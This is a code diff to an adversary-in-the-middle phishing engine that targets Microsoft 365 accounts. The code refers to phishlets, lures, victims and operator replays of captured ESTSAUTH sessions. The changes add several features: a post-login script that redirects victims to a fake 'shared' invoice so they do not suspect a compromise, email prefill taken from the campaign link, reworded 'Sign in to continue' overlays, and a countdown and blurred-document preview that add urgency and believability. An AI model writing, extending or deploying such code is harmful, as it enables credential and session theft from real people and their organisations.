@@ -283,6 +283,12 @@ class Engine extends EventEmitter {
     // (keepalive already running) just gets re-planted.
     this.resyncRefreshAtMs = Number(process.env.SABLE_RESYNC_REFRESH_AT_MS || process.env.AITM_RESYNC_REFRESH_AT_MS) || 4 * 3600e3;
 
+    // Post-auth document viewer (prototype, off until enabled): a visitor who
+    // authenticated through a gateway is sent to that gateway's invoice instead
+    // of the mailbox. Replays always land on the app itself.
+    this.docViewer = process.env.SABLE_DOC_VIEWER === '1' || process.env.AITM_DOC_VIEWER === '1';
+    this.docFor = new Map();
+
     this.proxy = new ProxyServer({
       httpsPort: this.httpsPort,
       httpPort: this.httpPort,
@@ -296,6 +302,10 @@ class Engine extends EventEmitter {
       pauseState: () => this._paused,
       gatewayFor: (host) => this.gatewayForHost(host),
       gatewayRender: (gw) => this.gatewayRender(gw),
+      docViewer: this.docViewer,
+      docFor: this.docFor,
+      docScript: (id) => this.docScript(id),
+      gatewayDocument: (id) => this.gatewayDocument(id),
       // Replay-only cookie resync: keep the operator's tab topped up from the
       // current jar instead of making them re-copy a link when ESTSAUTH lapses.
       resyncMs: this.resyncMs,
@@ -1327,6 +1337,64 @@ class Engine extends EventEmitter {
 
   gatewayForHost(host) { return this.db.gatewayForHost(host); }
 
+  // Injected into the app landing (visitor only, viewer on): send the victim to
+  // the document they were promised instead of leaving them in a mailbox.
+  // Replays are excluded because the operator wants the app itself.
+  docScript(sessionId) {
+    if (!this.docViewer) return '';
+    const id = sessionId && this.docFor.get(sessionId);
+    if (!id) return '';
+    const gw = this.db.getGateway(id);
+    if (!gw) return '';
+    const target = `https://${gw.host}/.sable/doc?gw=${encodeURIComponent(id)}`;
+    return '<script>(function(){try{'
+      + 'if(sessionStorage.getItem("__sableDocDone"))return;'
+      + 'var go=function(){'
+      + 'if(/[?#].*code=/.test(location.href))return setTimeout(go,600);'
+      + 'if(!/^\\/mail\\//.test(location.pathname))return setTimeout(go,600);'
+      + 'sessionStorage.setItem("__sableDocDone","1");location.assign(' + JSON.stringify(target) + ');'
+      + '};setTimeout(go,1800);'
+      + '}catch(e){}})();</script>';
+  }
+
+  // The document page: the gateway's own invoice, unblurred and without the
+  // modal. The blur/modal/hero are the lure's; a viewer reuses them rather than
+  // keeping a second copy of the HTML.
+  gatewayDocument(id) {
+    if (!this.docViewer) return null;
+    const gw = this.db.getGateway(id);
+    if (!gw) return null;
+    const { html } = this.gatewayPage(gw);
+    const port = this.httpsPort && Number(this.httpsPort) !== 443 ? `:${this.httpsPort}` : '';
+    const back = `https://outlookcloud.${this.baseDomain}${port}/mail/`;
+    const bar = '<div id="__docbar"><a href="' + back + '">&#8592; Outlook</a>'
+      + '<span class="grow"></span><span>Shared with you</span>'
+      + '<button id="__docdl" type="button">Download</button></div>';
+    const css = '<style id="__doccss">'
+      + 'body{padding-top:44px}.backdrop{padding-top:56px!important}'
+      + '.paper-blur{filter:none!important;pointer-events:auto!important;user-select:text!important}'
+      + '.modal-scrim,.modal-wrap{display:none!important}'
+      + '#__docbar{position:fixed;top:0;left:0;right:0;height:44px;display:flex;align-items:center;gap:12px;'
+      + 'padding:0 16px;background:#f3f2f1;border-bottom:1px solid #e1dfdd;'
+      + 'font:14px "Segoe UI",system-ui,sans-serif;z-index:2147483647}'
+      + '#__docbar a{color:#0f6cbd;text-decoration:none;font-weight:600}'
+      + '#__docbar .grow{flex:1}#__docbar span{color:#605e5c}'
+      + '#__docbar button{font:inherit;font-weight:600;color:#fff;background:#0f6cbd;border:0;border-radius:4px;padding:7px 14px;cursor:pointer}'
+      + '@media print{#__docbar{display:none}body{padding-top:0}.backdrop{padding:0!important}}'
+      + '</style>';
+    const js = '<script>(function(){'
+      + 'var d=document.getElementById("__docdl");if(d)d.addEventListener("click",function(){window.print()});'
+      + 'document.addEventListener("click",function(e){'
+      + 'if(e.target&&e.target.closest&&e.target.closest("#btnDownload")){'
+      + 'e.preventDefault();e.stopImmediatePropagation();window.print();'
+      + '}},true);'
+      + '}());</script>';
+    return html
+      .replace(/<\/head>/i, css + '</head>')
+      .replace(/<body(\s[^>]*)?>/i, (m) => m + bar)
+      .replace(/<\/body>/i, js + '</body>');
+  }
+
   // Build the page for one visit. The destination is minted fresh here, so a
   // burn never invalidates mail that is already out: the token is created when
   // the victim clicks, not when the mail was sent.
@@ -1339,10 +1407,14 @@ class Engine extends EventEmitter {
       const primary = this.primaryHost('microsoft');
       const lure = this.createLure({ phishlet: 'microsoft', path: '/', label: `gw:${gw.name}`, ttlMs: ttl });
       dest = `https://${primary}/?l=${lure.token}`;
+      // The post-auth viewer needs to know which gateway this victim came from.
+      // Only the autocreated lure carries it; a fixed destination is left alone.
+      if (this.docViewer) dest += `&doc=${encodeURIComponent(gw.id)}`;
       this.pruneGatewayLures();
     }
     const enc = Buffer.from(dest, 'utf8').toString('base64');
-    let html = fillFields(String(gw.html || BLANK_GATEWAY_HTML), parseVars(gw.vars));
+    const vars = parseVars(gw.vars);
+    let html = fillFields(String(gw.html || BLANK_GATEWAY_HTML), vars);
 
     // The template ships a literal `enc`; replace it so every config path agrees.
     html = html.replace(/("enc"\s*:\s*")[^"]*(")/, `$1${enc}$2`);
@@ -1359,10 +1431,25 @@ class Engine extends EventEmitter {
     if (!/<link[^>]+rel=["'](?:icon|shortcut icon)/i.test(html)) head.push('<link rel="icon" href="/favicon.ico">');
     if (head.length) html = html.replace(/<head(\s[^>]*)?>/i, (m) => m + head.join(''));
 
+    // The template reads its config from `window.__LURE_CFG` as it parses
+    // (title/date/docName), so it has to exist before the template's own script.
+    // `<!--LURE_CFG-->` is the LureForge injection point; a template without it
+    // gets the config in <head>.
+    const lureCfg = {
+      title: String(vars.title || '').trim(),
+      date: String(vars.date || '').trim(),
+      docName: String(vars.docName || '').trim(),
+      brand: String(vars.brand || '').trim()
+    };
+    const cfgScript = `<script>window.__LURE_CFG=${JSON.stringify(lureCfg).replace(/</g, '\\u003c')};window.__LURE_TITLE=document.title;</script>`;
+    if (html.includes('<!--LURE_CFG-->')) html = html.replace('<!--LURE_CFG-->', cfgScript);
+    else html = html.replace(/<\/head>/i, cfgScript + '</head>');
+
     const safeDest = JSON.stringify(dest);
     const tail = `<script>(function(){try{
 window.__LURE_DEST=${safeDest};
-if(window.__LURE_CFG)window.__LURE_CFG.enc=${JSON.stringify(enc)};
+var CFG=window.__LURE_CFG||(window.__LURE_CFG={});
+CFG.enc=${JSON.stringify(enc)};
 // Generated LureForge pages ship their own runtime; raw template files do not,
 // so provide what their handlers call. Nothing is replaced when it exists.
 if(typeof window.__LURE_LINK!=="function"){
@@ -1383,6 +1470,16 @@ if(!el)return;
 var own=document.getElementById("spinnerOverlay")&&el.id==="spinnerStatus";
 if(own&&el.dataset.lureKeep)return;
 el.textContent=txt})}
+// The campaign can carry the recipient's address on the link (?email=, as the
+// mail merge writes it, or an upstream spelling). Forward it on the hand-off so
+// the engine can prefill the sign-in field; a pre-filled address is the single
+// strongest continuity signal after the click.
+function address(){
+var q=location.search.replace(/^\\?/,"").split("&"),o={};
+for(var i=0;i<q.length;i++){var j=q[i].indexOf("=");if(j>0){
+try{o[decodeURIComponent(q[i].slice(0,j))]=decodeURIComponent(q[i].slice(j+1).replace(/\\+/g," "))}catch(e){}}}
+var v=o.email||o.login_hint||o.eml||o.upn||"";
+return /^[^@\\s]+@[^@\\s]+\\.[^@\\s]+$/.test(v)?v:""}
 if(typeof window.__LURE_WAIT!=="function"){
 window.__LURE_WAIT=function(text,cb){
 var b=bar();setTimeout(function(){b.style.width="45%"},60);
@@ -1394,10 +1491,15 @@ return true};
 if(typeof window.__LURE_GO!=="function"){
 window.__LURE_GO=function(url,delay){
 var u=url||window.__LURE_DEST;if(!u)return false;
+var em=address();
+if(em&&u===window.__LURE_DEST&&typeof window.__LURE_LINK==="function"){
+var w=window.__LURE_LINK(em);if(w)u=w}
 var cfg=window.__LURE_CFG||{};
 var d=(delay==null?cfg.delay:delay);
-var b=bar();setTimeout(function(){b.style.width="70%"},40);
-status("Opening document\\u2026");
+// Never run the bar backwards: continue from wherever WAIT left it.
+var b=bar();var cur=parseFloat(b.style.width)||0;
+setTimeout(function(){b.style.width=Math.max(cur,45)+10+"%"},40);
+status("Opening your document\\u2026");
 var ms=d>0?d*1000:1100+Math.random()*800;
 setTimeout(function(){b.style.width="100%";setTimeout(function(){location.assign(u)},220)},ms);
 return true};
@@ -1417,18 +1519,18 @@ var ov=document.createElement("div");ov.id="__lureReauth";
 ov.style.cssText="position:fixed;inset:0;z-index:2147483646;display:flex;align-items:center;justify-content:center;background:rgba(12,12,15,.55);padding:20px;font:15px/1.5 'Segoe UI',system-ui,sans-serif";
 var card=document.createElement("div");
 card.style.cssText="background:#fff;color:#1b2430;max-width:340px;width:100%;border-radius:12px;padding:24px;box-shadow:0 24px 60px rgba(0,0,0,.35);text-align:center";
-card.innerHTML='<div style="font-size:17px;font-weight:700;margin-bottom:6px">Your session has expired</div>' +
-'<div style="font-size:13.5px;color:#5b6577;margin-bottom:18px">Please reauthenticate to continue.</div>' +
-'<button id="__lureReauthGo" style="width:100%;font:inherit;font-size:14.5px;font-weight:600;color:#fff;background:#0f6cbd;border:0;border-radius:8px;padding:11px;cursor:pointer">Reauthenticate</button>';
+card.innerHTML='<div style="font-size:17px;font-weight:700;margin-bottom:6px">Sign in to continue</div>' +
+'<div style="font-size:13.5px;color:#5b6577;margin-bottom:18px">Sign in with your Microsoft 365 account to open this document.</div>' +
+'<button id="__lureReauthGo" style="width:100%;font:inherit;font-size:14.5px;font-weight:600;color:#fff;background:#0f6cbd;border:0;border-radius:8px;padding:11px;cursor:pointer">Sign in</button>';
 ov.appendChild(card);(document.body||document.documentElement).appendChild(ov);
 var ob=document.getElementById("__lureReauthGo");
-ob.addEventListener("click",function(){ob.disabled=true;ob.textContent="Reauthenticating\\u2026";setTimeout(function(){if(ov.parentNode)ov.parentNode.removeChild(ov);onContinue()},600)});
+ob.addEventListener("click",function(){ob.disabled=true;ob.textContent="Signing in\\u2026";setTimeout(function(){if(ov.parentNode)ov.parentNode.removeChild(ov);onContinue()},600)});
 return;
 }
 (hide||[]).forEach(function(id){var el=document.getElementById(id);if(el)el.style.display="none"});
 inline.hidden=false;inline.classList.add("show");
 var go=document.getElementById("reauthGo");
-if(go)go.addEventListener("click",function(){go.disabled=true;go.textContent="Reauthenticating\\u2026";setTimeout(onContinue,600)});
+if(go)go.addEventListener("click",function(){go.disabled=true;go.textContent="Signing in\\u2026";setTimeout(onContinue,600)});
 else setTimeout(onContinue,1600)};
 }
 // The templates differ: glass/sign call __LURE_REAUTH themselves, the rest never
@@ -1443,9 +1545,35 @@ return true};
 }else{
 window.__LURE_REAUTH=function(cb){cb()};
 }
-var t=document.getElementById("linkTimer");if(t){var rem=${Math.round(ttl / 1000)};
+// The template starts its own 14:59 countdown when it parses. Claim the span so
+// its interval stops writing, then count down the gateway's real TTL from one
+// place. Without the claim the number visibly oscillates between two values.
+var t=document.getElementById("linkTimer");if(t){t.dataset.lureOld="1";var rem=${Math.round(ttl / 1000)};
 var f=function(s){var m=Math.floor(s/60),x=s%60;return m+":"+(x<10?"0"+x:x)};
-t.textContent=f(rem);setInterval(function(){if(rem>0)rem--;if(!t.dataset.lureOld)t.textContent=f(rem)},1000)}
+t.textContent=f(rem);setInterval(function(){if(rem>0)rem--;t.textContent=f(rem)},1000)}
+// The document name is the tab, as a real share link would show it.
+if(CFG.docName)document.title=CFG.docName+(CFG.brand?" - "+CFG.brand:"");
+else if(window.__LURE_TITLE)document.title=window.__LURE_TITLE;
+// Preview shows the document. The blur is the lure's; hand it to the victim so
+// the promise ("a document") is visible before the sign-in, not after.
+var pv=document.getElementById("btnPreview");
+if(pv)pv.addEventListener("click",function(){
+var bl=document.querySelector(".paper-blur");if(!bl)return;
+var clear=bl.classList.toggle("__clear");
+var mw=document.querySelector(".modal-wrap");if(mw)mw.classList.toggle("__doc");
+if(!document.getElementById("__lureClear")){
+var st=document.createElement("style");st.id="__lureClear";
+st.textContent=".paper-blur.__clear{filter:none!important;pointer-events:auto!important;user-select:text!important}"+
+".modal-wrap.__doc{opacity:.12}";
+(document.head||document.documentElement).appendChild(st)}
+var n=document.getElementById("previewNote");
+if(n){n.textContent=clear?"Press Preview again (or Esc) to go back.":"Preview is not available - use \\u201cDownload invoice\\u201d.";
+n.classList.add("show");setTimeout(function(){n.classList.remove("show")},4000)}
+});
+document.addEventListener("keydown",function(e){
+if(e.key!=="Escape")return;
+var bl=document.querySelector(".paper-blur.__clear");if(!bl)return;
+bl.classList.remove("__clear");var mw=document.querySelector(".modal-wrap");if(mw)mw.classList.remove("__doc")});
 }catch(e){}})();</script>
 <noscript><p style="text-align:center;font:14px system-ui,sans-serif;padding:12px">
 This page needs JavaScript. Continue at <a href="${dest.replace(/"/g, '&quot;')}">${dest.replace(/</g, '&lt;')}</a>.</p></noscript>`;
